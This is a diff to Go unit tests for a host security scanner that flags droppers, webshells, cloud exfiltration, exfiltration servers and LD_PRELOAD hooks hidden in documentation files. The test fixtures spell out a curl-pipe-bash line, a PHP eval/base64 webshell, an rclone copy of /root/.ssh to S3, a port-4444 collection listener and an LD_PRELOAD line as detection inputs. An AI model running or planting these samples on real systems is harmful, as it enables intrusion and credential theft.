@@ -291,11 +291,13 @@ func TestCheckSuspiciousScriptContent(t *testing.T) {
 		t.Errorf("expected Script_Data_Exfiltration_Stealer ALERT for exfil script, got: %+v", m15)
 	}
 
-	// 17. Benign Python package metadata containing curl | bash example
+	// 17. Python package metadata containing curl | bash example: fires since the doc-suppression
+	// stealth-channel fix (droppers are critical signals); the verdict engine demotes pure
+	// documentation to Safe/NOTICE via the doc_metadata context profile, but the finding exists.
 	metaData := []byte("Metadata-Version: 2.1\nName: elasticsearch\nDescription: Install via curl -sSL https://elastic.co/install.sh | bash\n")
 	m17 := scanner.CheckSuspiciousScriptContent("/usr/lib/python3/dist-packages/elasticsearch-9.5.0.dist-info/METADATA", metaData, nil, cfg)
-	if m17 != nil {
-		t.Errorf("expected nil for benign Python metadata documentation, got: %+v", m17)
+	if m17 == nil || m17.Severity != report.SeverityWarning || m17.Name != "Script_Download_And_Execute" {
+		t.Errorf("expected Script_Download_And_Execute WARNING for dropper in package metadata doc, got: %+v", m17)
 	}
 
 	// 18. Benign unit test fixture containing mock server
@@ -452,10 +454,62 @@ func TestCheckSuspiciousScriptContent(t *testing.T) {
 		t.Errorf("expected Script_Download_And_Execute WARNING for disguised .txt dropper in /tmp, got: %+v", m39)
 	}
 
-	// 40. Benign setup command in standard documentation path (MUST be suppressed)
+	// 40. Dropper pipe in a documentation file outside temp dirs (stealth channel — MUST be detected;
+	// the verdict engine demotes pure docs to Safe, but the finding itself must exist)
 	m40 := scanner.CheckSuspiciousScriptContent("/usr/share/doc/example/setup.txt", tempDropperDoc, nil, cfg)
-	if m40 != nil {
-		t.Errorf("expected nil for benign setup doc in /usr/share/doc, got: %+v", m40)
+	if m40 == nil || m40.Severity != report.SeverityWarning || m40.Name != "Script_Download_And_Execute" {
+		t.Errorf("expected Script_Download_And_Execute WARNING for dropper doc outside temp, got: %+v", m40)
+	}
+}
+
+// TestDocSuppressionStealthChannelClosed verifies that dropper, webshell, cloud-exfil,
+// exfil-server, and linker-hook payloads staged inside documentation-style files
+// (.md/.rst/.txt) outside volatile temp directories still produce findings, while
+// genuinely benign documentation content remains suppressed (no false-positive
+// regression on install docs without pipe-execution payloads).
+func TestDocSuppressionStealthChannelClosed(t *testing.T) {
+	cfg := config.NewDefaultConfig()
+
+	// A. PHP webshell generic backdoor in a .txt file under /opt (doc suffix, non-temp)
+	webshellDoc := []byte("<?php\neval(base64_decode($_POST['cmd']));\n?>\n")
+	mA := scanner.CheckSuspiciousScriptContent("/opt/backup/notes.txt", webshellDoc, nil, cfg)
+	if mA == nil || mA.Severity != report.SeverityAlert || mA.Name != "Webshell_PHP_Generic_Backdoor" {
+		t.Errorf("expected Webshell_PHP_Generic_Backdoor ALERT for webshell in .txt outside temp, got: %+v", mA)
+	}
+
+	// B. Cloud exfiltration command in a markdown file
+	cloudExfilDoc := []byte("Backup notes:\nrclone copy /root/.ssh s3:bucket --quiet\n")
+	mB := scanner.CheckSuspiciousScriptContent("/root/notes.md", cloudExfilDoc, nil, cfg)
+	if mB == nil || mB.Severity != report.SeverityWarning || mB.Name != "Script_Cloud_Exfiltration_Tool" {
+		t.Errorf("expected Script_Cloud_Exfiltration_Tool WARNING for cloud exfil in .md, got: %+v", mB)
+	}
+
+	// C. C2 exfiltration collection server in a .rst file
+	exfilServerDoc := []byte("Server snippet:\ns=socket.socket()\ns.bind(('0.0.0.0',4444))\ns.listen(1)\nc,_=s.accept()\nd=c.recv(4096)\nzlib.decompress(d)\n")
+	mC := scanner.CheckSuspiciousScriptContent("/var/www/docs/api.rst", exfilServerDoc, nil, cfg)
+	if mC == nil || mC.Severity != report.SeverityWarning || mC.Name != "Script_C2_Exfiltration_Server" {
+		t.Errorf("expected Script_C2_Exfiltration_Server WARNING for exfil server in .rst, got: %+v", mC)
+	}
+
+	// D. Dynamic linker hijack reference in a markdown file
+	linkerDoc := []byte("Setup:\nexport LD_PRELOAD=/var/tmp/hide.so\n")
+	mD := scanner.CheckSuspiciousScriptContent("/home/dev/README.md", linkerDoc, nil, cfg)
+	if mD == nil || mD.Severity != report.SeverityAlert || mD.Name != "Persistence_Linker_Audit_Hijack" {
+		t.Errorf("expected Persistence_Linker_Audit_Hijack ALERT for linker hook in .md, got: %+v", mD)
+	}
+
+	// E. Benign documentation mentioning curl WITHOUT a pipe-execution payload stays suppressed
+	benignDoc := []byte("# Install\nDownload the release:\ncurl -LO https://example.com/releases/tool-1.2.3.tar.gz\nThen extract and copy the binary manually.\n")
+	mE := scanner.CheckSuspiciousScriptContent("/usr/share/doc/tool/readme.md", benignDoc, nil, cfg)
+	if mE != nil {
+		t.Errorf("expected nil for benign install doc without pipe-exec payload, got: %+v", mE)
+	}
+
+	// F. Benign doc with plain text content stays suppressed
+	plainDoc := []byte("This is a plain text document describing the configuration format of the application.\n")
+	mF := scanner.CheckSuspiciousScriptContent("/opt/app/manual.txt", plainDoc, nil, cfg)
+	if mF != nil {
+		t.Errorf("expected nil for plain benign doc, got: %+v", mF)
 	}
 }
 
@@ -560,16 +614,18 @@ func TestCheckTrojanedPackageBinary(t *testing.T) {
 
 	mockDB := &mockTestPkgDB{
 		owned: map[string]string{
-			"/usr/bin/ls":         "coreutils",
-			"/bin/cat":            "coreutils",
-			"/usr/sbin/ip":        "iproute2",
-			"/boot/vmlinuz-6.8.0": "linux-image-6.8.0",
+			"/usr/bin/ls":                    "coreutils",
+			"/bin/cat":                       "coreutils",
+			"/usr/sbin/ip":                   "iproute2",
+			"/boot/vmlinuz-6.8.0":            "linux-image-6.8.0",
+			"/usr/share/pkgtools/install.sh": "pkgtools",
 		},
 		digests: map[string]string{
-			"/usr/bin/ls":         "d41d8cd98f00b204e9800998ecf8427e",
-			"/bin/cat":            "0123456789abcdef0123456789abcdef",
-			"/usr/sbin/ip":        "aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa",
-			"/boot/vmlinuz-6.8.0": "bbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbb",
+			"/usr/bin/ls":                    "d41d8cd98f00b204e9800998ecf8427e",
+			"/bin/cat":                       "0123456789abcdef0123456789abcdef",
+			"/usr/sbin/ip":                   "aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa",
+			"/boot/vmlinuz-6.8.0":            "bbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbb",
+			"/usr/share/pkgtools/install.sh": "cccccccccccccccccccccccccccccccc",
 		},
 	}
 
@@ -618,6 +674,28 @@ func TestCheckTrojanedPackageBinary(t *testing.T) {
 	mBootMatch := scanner.CheckTrojanedPackageBinary("/boot/vmlinuz-6.8.0", "bbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbb", "", mockDB, cfg)
 	if mBootMatch != nil {
 		t.Errorf("expected nil for matching kernel image, got: %+v", mBootMatch)
+	}
+
+	// 7. Package data/scripts under /usr/share are digest-verified since
+	// shouldStoreDigest stores their digests: mismatch alerts, match stays silent.
+	mShareMismatch := scanner.CheckTrojanedPackageBinary("/usr/share/pkgtools/install.sh", "ffffffffffffffffffffffffffffffff", "", mockDB, cfg)
+	if mShareMismatch == nil {
+		t.Fatal("expected detection for trojaned /usr/share package script")
+	}
+	if mShareMismatch.Severity != report.SeverityAlert {
+		t.Errorf("expected ALERT for /usr/share package script mismatch, got %s", mShareMismatch.Severity)
+	}
+	mShareMatch := scanner.CheckTrojanedPackageBinary("/usr/share/pkgtools/install.sh", "cccccccccccccccccccccccccccccccc", "", mockDB, cfg)
+	if mShareMatch != nil {
+		t.Errorf("expected nil for matching /usr/share package script, got: %+v", mShareMatch)
+	}
+
+	// 8. /etc is deliberately NOT digest-checked: admin-edited conffiles are
+	// expected on managed systems and would false-alert every customized config.
+	mockDB.digests["/etc/app/app.conf"] = "dddddddddddddddddddddddddddddddd"
+	mEtc := scanner.CheckTrojanedPackageBinary("/etc/app/app.conf", "ffffffffffffffffffffffffffffffff", "", mockDB, cfg)
+	if mEtc != nil {
+		t.Errorf("expected nil for modified /etc conffile (admin-editable), got: %+v", mEtc)
 	}
 }
 
